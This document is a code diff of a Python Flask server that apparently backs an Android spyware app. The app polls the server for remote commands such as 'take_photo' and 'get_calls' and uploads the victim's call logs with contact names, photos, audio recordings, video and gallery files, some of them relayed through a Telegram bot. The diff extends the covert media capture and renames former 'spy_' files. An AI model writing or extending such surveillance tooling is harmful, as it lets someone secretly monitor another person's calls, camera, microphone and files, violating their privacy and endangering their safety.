@@ -26,21 +26,18 @@ LAST_MEDIA_FILE = 'last_media.json'
 META_FILE = 'meta.json'
 NOTIFY_FILE = 'notifications.json'
 CALL_LOGS_FILE = 'call_logs.json'
-COMMANDS_FILE = 'commands.json' # NAYA: Commands store karne ke liye
+COMMANDS_FILE = 'commands.json'
 MEDIA_TTL_SECONDS = 10 * 60
 
 def load_json(path, default=None):
     if not os.path.exists(path):
         return default if default is not None else {}
     try:
-        with open(path, 'r') as f:
-            return json.load(f)
-    except Exception:
-        return default if default is not None else {}
+        with open(path, 'r') as f: return json.load(f)
+    except Exception: return default if default is not None else {}
 
 def save_json(path, data):
-    with open(path, 'w') as f:
-        json.dump(data, f, indent=2)
+    with open(path, 'w') as f: json.dump(data, f, indent=2)
 
 def load_accounts(): return load_json(ACCOUNTS_FILE)
 def save_accounts(a): save_json(ACCOUNTS_FILE, a)
@@ -91,15 +88,6 @@ def schedule_delete(chat_id, message_id, delay=1800):
         try: bot.delete_message(chat_id=chat_id, message_id=message_id)
         except Exception: pass
     threading.Thread(target=delete_job, daemon=True).start()
-
-def fmt_caption(meta, denied=False):
-    lines = []
-    if denied: lines.append("🚫 **PERMISSION NOT ALLOWED**")
-    if meta.get("battery") is not None:
-        b = meta["battery"]; ch = "⚡ Charging" if meta.get("charging") else "🔋"
-        lines.append(f"{ch} Battery: **{int(b)}%**")
-    if meta.get("device_name"): lines.append(f"📱 Device: **{meta['device_name']}**")
-    return "\n".join(lines)
 
 def cleanup_worker():
     while True:
@@ -196,12 +184,11 @@ def api_call_logs(admin_id):
     if admin_id != request.admin_id: return jsonify([])
     return jsonify(load_calls().get(admin_id, []))
 
-# --- COMMAND SYSTEM ---
 @app.route('/api/send_command', methods=['POST'])
 @login_required
 def send_command():
     data = request.get_json() or {}
-    cmd_type = data.get('type') # 'get_calls', 'take_photo'
+    cmd_type = data.get('type')
     admin_id = request.admin_id
     
     cmds = load_cmds()
@@ -212,11 +199,10 @@ def send_command():
 
 @app.route('/get_command/<admin_id>', methods=['GET'])
 def get_command(admin_id):
-    # APK isko poll karega
     cmds = load_cmds()
     admin_cmds = cmds.get(admin_id, [])
     if admin_cmds:
-        cmd = admin_cmds.pop(0) # Ek baar chalne ke baad hata do
+        cmd = admin_cmds.pop(0)
         save_cmds(cmds)
         return jsonify({"command": cmd['type']})
     return jsonify({"command": "none"})
@@ -265,23 +251,34 @@ def upload_call_log():
         all_calls = load_calls()
         admin_calls = all_calls.get(admin_id, [])
         admin_calls.insert(0, {
-            "number": data.get('number'), "type": data.get('type'), 
-            "duration": data.get('duration'), "time": data.get('time')
+            "number": data.get('number'), "name": data.get('name', 'Unknown'), 
+            "type": data.get('type'), "duration": data.get('duration'), "time": data.get('time')
         })
-        all_calls[admin_id] = admin_calls[:50] # Latest 50
+        all_calls[admin_id] = admin_calls[:50]
         save_calls(all_calls)
         return jsonify({"status": "ok"}), 200
     except Exception as e: return jsonify({"error": str(e)}), 500
 
-@app.route('/upload_remote_photo', methods=['POST'])
-def upload_remote_photo():
+# REMOTE MEDIA UPLOAD ROUTE (Photo, Audio, Video, Gallery)
+@app.route('/upload_remote_media', methods=['POST'])
+def upload_remote_media():
     try:
         admin_id = request.form.get('admin_id')
-        if 'photo' in request.files:
-            file = request.files['photo']
+        media_type = request.form.get('type', 'photo') # photo, audio, video, gallery
+        
+        if not admin_id: return jsonify({"error": "no admin"}), 400
+        
+        if media_type == 'gallery':
+            media_type = 'photo' # Gallery ko photo folder me save karega
+            
+        if 'file' in request.files:
+            file = request.files['file']
             data = file.read()
-            folder = get_admin_dir(admin_id, 'photo')
-            filename = f"spy_{int(time.time()*1000)}.jpg"
+            folder = get_admin_dir(admin_id, media_type)
+            
+            ext = ".jpg" if media_type == 'photo' else (".webm" if media_type == 'video' else ".m4a")
+            filename = f"remote_{int(time.time()*1000)}{ext}"
+            
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
             return jsonify({"status": "ok"}), 200
@@ -308,8 +305,6 @@ def upload_file():
             except: pass
         if request.form.get('charging') is not None: client_meta['charging'] = request.form.get('charging') == '1'
         if client_meta: set_meta(admin_id, client_meta)
-        current_meta = load_meta().get(admin_id, {})
-        caption_suffix = fmt_caption(current_meta)
 
         if 'photo' in request.files:
             file = request.files['photo']; data = file.read()
@@ -317,13 +312,6 @@ def upload_file():
             filename = f"img_{timestamp}.jpg"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    cap = "📸 **Live Capture**" + (f"\n\n{caption_suffix}" if caption_suffix else "")
-                    msg = bot.send_photo(chat_id, bio, caption=cap, parse_mode="Markdown")
-                    schedule_delete(chat_id, msg.message_id)
-                except Exception as e: print(f"[photo send err] {e}")
         elif 'audio' in request.files:
             file = request.files['audio']; data = file.read()
             folder = get_admin_dir(admin_id, 'audio')
